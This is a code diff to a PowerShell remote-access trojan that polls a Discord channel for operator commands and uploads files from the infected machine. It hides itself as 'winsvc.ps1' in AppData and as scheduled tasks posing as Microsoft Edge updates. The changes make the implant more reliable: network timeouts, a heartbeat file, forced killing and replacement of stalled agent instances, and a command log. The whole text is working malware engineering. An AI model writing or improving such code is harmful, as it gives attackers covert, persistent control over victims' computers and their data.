@@ -15,16 +15,56 @@ $PollMs      = 3000
 $MaxUpload   = 9MB
 $MaxLines    = 45
 $Ua          = 'DiscordBot (https://localhost, 1.0)'
+# PS 5.1 defaults Invoke-RestMethod to an infinite timeout; a stalled socket
+# then freezes the whole poller with no error and no CPU. Always bound it.
+$TimeOut     = 20
 $Id          = $env:COMPUTERNAME.ToUpper()
 $PersistDir  = Join-Path $env:APPDATA 'Microsoft\Windows\SystemData'
 $PersistPath = Join-Path $PersistDir 'winsvc.ps1'
 $TaskName    = 'MicrosoftEdgeUpdateTaskCore'
 $TaskName2   = 'MicrosoftEdgeUpdateTaskMachineUA'
 
-# One instance per machine. A 5-minute watchdog task re-launches, this keeps
-# those no-ops cheap instead of stacking pollers.
+# One instance per machine. The 5-minute task re-launches, this keeps those
+# no-ops cheap instead of stacking pollers - but a wedged poller would hold the
+# mutex forever, so a stale heartbeat lets the task kill and replace it.
+$BeatPath   = Join-Path $env:TEMP 'winsvc.beat'
+$LogPath    = Join-Path $env:TEMP 'winsvc.log'
+
+# Commands only: enough to see what a wedged instance was doing last.
+function Log([string]$m) {
+    try {
+        if ((Test-Path $LogPath) -and (Get-Item $LogPath -Force).Length -gt 200KB) {
+            Remove-Item $LogPath -Force
+        }
+        [IO.File]::AppendAllText($LogPath, (Get-Date -Format 'HH:mm:ss') + ' ' + $m + "`r`n")
+    } catch { }
+}
 $lockHandle = New-Object System.Threading.Mutex($false, "Local\c2_$Id")
-if (-not $lockHandle.WaitOne(0)) { exit }
+
+function Test-HeartbeatStale {
+    if (-not (Test-Path $BeatPath)) { return $true }
+    $age = (Get-Date) - (Get-Item $BeatPath -Force).LastWriteTime
+    return ($age.TotalMinutes -ge 4)
+}
+
+function Stop-StaleAgents {
+    Get-CimInstance Win32_Process -Filter "Name='powershell.exe'" -EA SilentlyContinue |
+        Where-Object {
+            $_.ProcessId -ne $PID -and
+            ($_.CommandLine -like '*winsvc.ps1*' -or $_.CommandLine -like '*esp32-rat\a.ps1*')
+        } |
+        ForEach-Object { Stop-Process -Id $_.ProcessId -Force -EA SilentlyContinue }
+}
+
+if (-not $lockHandle.WaitOne(0)) {
+    if (Test-HeartbeatStale) {
+        Stop-StaleAgents
+        Start-Sleep -Seconds 3
+        if (-not $lockHandle.WaitOne(0)) { exit }
+    } else {
+        exit
+    }
+}
 
 Add-Type -AssemblyName System.Net.Http
 Add-Type -AssemblyName System.Windows.Forms
@@ -42,7 +82,7 @@ public static class Kbd {
 "@
 
 $H  = @{ Authorization = "Bot $BotToken"; 'User-Agent' = $Ua }
-$Me = Invoke-RestMethod "$Api/users/@me" -Headers $H
+$Me = Invoke-RestMethod "$Api/users/@me" -Headers $H -TimeoutSec $TimeOut
 $BotId = $Me.id
 
 # ---------- transport ----------
@@ -51,12 +91,12 @@ function Send-Msg([string]$t) {
     if ($t.Length -gt 1900) { $t = $t.Substring(0, 1900) + "`n...(truncated)" }
     $b = @{ content = $t } | ConvertTo-Json -Compress
     Invoke-RestMethod "$Api/channels/$ChannelId/messages" -Headers $H -Method Post `
-        -ContentType 'application/json' -Body $b | Out-Null
+        -ContentType 'application/json' -Body $b -TimeoutSec $TimeOut | Out-Null
 }
 
 function Send-File([string]$path, [string]$caption, [string]$mime) {
     $c = New-Object System.Net.Http.HttpClient
-    $c.Timeout = [TimeSpan]::FromSeconds(120)
+    $c.Timeout = [TimeSpan]::FromSeconds(90)
     $c.DefaultRequestHeaders.Add('Authorization', "Bot $BotToken")
     $c.DefaultRequestHeaders.Add('User-Agent', $Ua)
     $f = New-Object System.Net.Http.MultipartFormDataContent
@@ -98,7 +138,7 @@ function Install-Persist {
 
 function Get-InitialTarget {
     try {
-        $m = @(Invoke-RestMethod "$Api/channels/$ChannelId/messages?limit=50" -Headers $H)
+        $m = @(Invoke-RestMethod "$Api/channels/$ChannelId/messages?limit=50" -Headers $H -TimeoutSec $TimeOut)
         foreach ($x in $m) {
             if ($x.author.id -eq $BotId) { continue }
             if ($x.content -match '^!select\s+(\S+)') { return $Matches[1] }
@@ -306,7 +346,7 @@ $Target = Get-InitialTarget
 $lastId = ''
 # Seed from the newest message so the history window is never replayed as commands.
 try {
-    $seed = @(Invoke-RestMethod "$Api/channels/$ChannelId/messages?limit=1" -Headers $H)
+    $seed = @(Invoke-RestMethod "$Api/channels/$ChannelId/messages?limit=1" -Headers $H -TimeoutSec $TimeOut)
     if ($seed.Count -gt 0) { $lastId = [string]$seed[0].id }
 } catch {}
 
@@ -316,11 +356,17 @@ Send-Msg (Fence ((Get-Card) + "`npersist " + (Test-Path $PersistPath) + "`ntarge
 
 if ($PSCommandPath -ne $PersistPath) { Install-Persist }
 
+$beatTick = 0
 while ($true) {
+    # Touch the heartbeat so a wedged instance can be spotted and replaced.
+    if (($beatTick % 10) -eq 0) {
+        [IO.File]::WriteAllText($BeatPath, (Get-Date).ToString('o'))
+    }
+    $beatTick++
     try {
         $u = "$Api/channels/$ChannelId/messages?limit=25"
         if ($lastId) { $u += "&after=$lastId" }
-        $msgs = @(Invoke-RestMethod $u -Headers $H)
+        $msgs = @(Invoke-RestMethod $u -Headers $H -TimeoutSec $TimeOut)
 
         # IDs are 19-digit snowflakes; Measure-Object turns them into Double and
         # [string] then yields "1.58...E+18", which Discord rejects as after=.
@@ -346,6 +392,7 @@ while ($true) {
 
             # A throw used to fall into the outer catch and leave the channel
             # silent, which made every failing command look like a dead agent.
+            Log ("> $verb $arg")
             try {
                 switch ($verb) {
                     'select' {
@@ -377,11 +424,16 @@ while ($true) {
                         }
                     }
                 }
+                Log ("< $verb")
             } catch {
-                Send-Msg ("[$Id] !$verb failed: " + $_.Exception.GetBaseException().Message)
+                $em = $_.Exception.GetBaseException().Message
+                Log ("! $verb : $em")
+                Send-Msg ("[$Id] !$verb failed: " + $em)
             }
         }
     } catch {
+        $em = $_.Exception.GetBaseException().Message
+        Log ("poll: " + $em)
         $code = $_.Exception.Response.StatusCode.value__
         if ($code -eq 429) { Start-Sleep -Seconds 6 } else { Start-Sleep -Seconds 5 }
     }
